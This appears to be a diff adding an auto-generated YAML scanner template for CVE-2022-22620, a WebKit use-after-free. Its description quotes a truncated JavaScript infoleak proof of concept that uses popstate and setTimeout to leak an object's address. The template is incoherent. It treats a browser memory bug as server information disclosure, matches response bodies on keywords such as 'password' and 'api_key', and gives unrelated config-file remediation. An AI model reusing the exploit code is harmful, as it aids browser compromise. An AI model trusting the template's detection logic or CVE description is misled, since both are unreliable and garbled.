@@ -1,0 +1,147 @@
+Id:
+VulnIde: 'vuln-Tss-6394'
+Name: 'Apple多款产品资源管理错误漏洞（CVE-2022-22620）'
+CVEId: 'CVE-2022-22620'
+PrivilegeVuln: 0
+Enabled: true
+Level: medium
+RequestConfigs:
+  - Method: GET
+    Url: '/releases/webkitgtk-2.34.3.tar.xz'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      password
+      username
+      database
+      jdbc:
+      mysql://
+      配置
+      password=
+      DB_PASSWORD
+      api_key
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-200'
+CvssScore: '6.5'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】Apple多款产品资源管理错误漏洞（CVE-2022-22620）
+  
+  【复现要点（语料节选）】
+  %3Ch1%3ECVE — 2022 — 22620— "僵尸"%3C/h1%3E
+  %3Cp%3ESafari中免费后搜索%3Cbr%3E
+  Infoleak Exploit -泄露JSObop的地址%3C/p%3E
+  %3Cp%3E在webkitgtk-2.34.3（UBUNTU 64）上测试：https://webkitgtk.org/releases/webkitgtk-2.34.3.tar.xz%3C/p%3E
+  %3Cp%3EGoogle Project Zero的原始收件箱：%3Cbr%3E
+  %3Ca href="https://googleprojectzero.github.io/0days-in-the-wild//0day-RCAs/2022/CVE-2022-22620.html"%3Ehttps://googleprojectzero.github.io/0days-in-the-wild//0day-RCAs/2022/CVE-2022-22620.html%3C/a%3E%3C/p%3E
+  %3Cbr%3E%3Cbr%3E%3Cbr%3E
+  <!DOCTYPE html>
+  <html>
+   
+  <script>
+  x = [1.1];
+     
+  var buffer      = new ArrayBuffer(8);
+  var byteView    = new Uint8Array(buffer);
+  var uint32View  = new Uint32Array(buffer);
+  var float64View = new Float64Array(buffer);
+  function myfunc3(leaked,b,c,d,e,f,g,h,i,j,k,l)
+  {
+  if( leaked!=x) {
+  float64View[0] = leaked;
+  alert("Leaked object: 0x"+ (uint32View[1]|0x20000).toString(16)  + (uint32View[0]>>8).toString(16) );
+  }
+  //console.log(arguments);
+  }                
+          
+  function myfunc(a,b,c,d,e,f,g,h,i,j,k,l)
+  {
+  }        
+          
+  function test_poc_safari()
+      {
+   window.addEventListener('popstate', (event) => { 
+        
+   event = null;
+   for(i=0; i<15750; i++) setTimeout(myfunc3,15000,x,0x61,2,3,4,5,6,7,8,9,10,11);
+  
+  【判定依据】响应体出现敏感信息特征（配置项/密码/连接串）即判定。
+  【语料来源】xsssql（xsssql/aid-13237）
+Solution: |-
+  关闭调试与详细错误输出，移除敏感配置/备份文件，最小化接口返回字段。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=113237
+  https://github.com/springsec/CVE-2022-22620
+  https://googleprojectzero.github.io/0days-in-the-wild//0day-RCAs/2022/CVE-2022-22620.html
+  https://googleprojectzero.github.io/0days-in-the-wild//0day-RCAs/2022/CVE-2022-22620.html%3C/a%3E%3C/p%3E
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Apple多款产品资源管理错误漏洞（CVE-2022-22620）
+    Description: |
+      【语料描述】Apple多款产品资源管理错误漏洞（CVE-2022-22620）
+      
+      【复现要点（语料节选）】
+      %3Ch1%3ECVE — 2022 — 22620— "僵尸"%3C/h1%3E
+      %3Cp%3ESafari中免费后搜索%3Cbr%3E
+      Infoleak Exploit -泄露JSObop的地址%3C/p%3E
+      %3Cp%3E在webkitgtk-2.34.3（UBUNTU 64）上测试：https://webkitgtk.org/releases/webkitgtk-2.34.3.tar.xz%3C/p%3E
+      %3Cp%3EGoogle Project Zero的原始收件箱：%3Cbr%3E
+      %3Ca href="https://googleprojectzero.github.io/0days-in-the-wild//0day-RCAs/2022/CVE-2022-22620.html"%3Ehttps://googleprojectzero.github.io/0days-in-the-wild//0day-RCAs/2022/CVE-2022-22620.html%3C/a%3E%3C/p%3E
+      %3Cbr%3E%3Cbr%3E%3Cbr%3E
+      <!DOCTYPE html>
+      <html>
+       
+      <script>
+      x = [1.1];
+         
+      var buffer      = new ArrayBuffer(8);
+      var byteView    = new Uint8Array(buffer);
+      var uint32View  = new Uint32Array(buffer);
+      var float64View = new Float64Array(buffer);
+      function myfunc3(leaked,b,c,d,e,f,g,h,i,j,k,l)
+      {
+      if( leaked!=x) {
+      float64View[0] = leaked;
+      alert("Leaked object: 0x"+ (uint32View[1]|0x20000).toString(16)  + (uint32View[0]>>8).toString(16) );
+      }
+      //console.log(arguments);
+      }                
+              
+      function myfunc(a,b,c,d,e,f,g,h,i,j,k,l)
+      {
+      }        
+              
+      function test_poc_safari()
+          {
+       window.addEventListener('popstate', (event) => { 
+            
+       event = null;
+       for(i=0; i<15750; i++) setTimeout(myfunc3,15000,x,0x61,2,3,4,5,6,7,8,9,10,11);
+      
+      【判定依据】响应体出现敏感信息特征（配置项/密码/连接串）即判定。
+      【语料来源】xsssql（xsssql/aid-13237）
+    Solution: |
+      关闭调试与详细错误输出，移除敏感配置/备份文件，最小化接口返回字段。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Information Disclosure (xsssql aid-13237)
+    Description: |
+      [Corpus] Information Disclosure in the component described by the article (aid-13237). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Disable debug and verbose errors, remove sensitive config/backup files, and minimize fields returned by APIs.
+    AffectedProducts: ""
